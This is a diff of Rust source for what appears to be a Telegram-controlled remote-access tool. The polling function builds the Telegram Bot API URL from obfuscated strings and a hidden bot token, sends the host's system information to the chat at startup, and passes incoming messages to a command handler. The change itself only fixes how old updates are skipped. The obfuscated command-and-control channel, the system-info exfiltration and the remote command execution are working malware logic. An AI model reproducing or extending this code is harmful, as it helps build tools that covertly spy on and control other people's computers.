@@ -6,24 +6,33 @@ pub use api::{send_message, send_file, escape_html};
 use reqwest::blocking::Client;
 use serde_json::Value;
 use std::time::Duration;
+use obfstr::obfstr;
 use crate::sysinfo::get_system_info;
 use crate::commands::sys;
-use obfstr::obfstr;
 
 pub fn poll_bot() {
     let client = Client::builder()
         .timeout(Duration::from_secs(15))
         .build()
         .unwrap();
-    let url = obfstr!("https://api.telegram.org/bot").to_string() + &crate::config::bot_token() + obfstr!("/getUpdates");
+    let base = obfstr!("https://api.telegram.org/bot").to_string();
+    let token = crate::config::bot_token();
+    let url = base + &token + obfstr!("/getUpdates");
 
-    // BUGFIX: skip all pending updates on startup — offset=-1 returns only latest
-    let _ = client.get(&url).query(&[
+    // FIX: skip ALL old updates — get latest update_id, set offset past it
+    let mut last_update: i64 = 0;
+    if let Ok(resp) = client.get(&url).query(&[
         ("offset", "-1".to_string()),
         ("timeout", "0".to_string()),
-    ]).send();
-
-    let mut last_update: i64 = 0;
+    ]).send() {
+        if let Ok(json) = resp.json::<Value>() {
+            if let Some(result) = json["result"].as_array() {
+                if let Some(last) = result.last() {
+                    last_update = last["update_id"].as_i64().unwrap_or(0) + 1;
+                }
+            }
+        }
+    }
 
     let _ = send_message(&client, &get_system_info());
 
@@ -37,7 +46,7 @@ pub fn poll_bot() {
                 if let Some(result) = json["result"].as_array() {
                     for update in result {
                         let update_id = update["update_id"].as_i64().unwrap_or(0);
-                        if update_id > last_update {
+                        if update_id >= last_update {
                             last_update = update_id + 1;
                             if let Some(text) = update["message"]["text"].as_str() {
                                 handler::handle_command(&client, text);
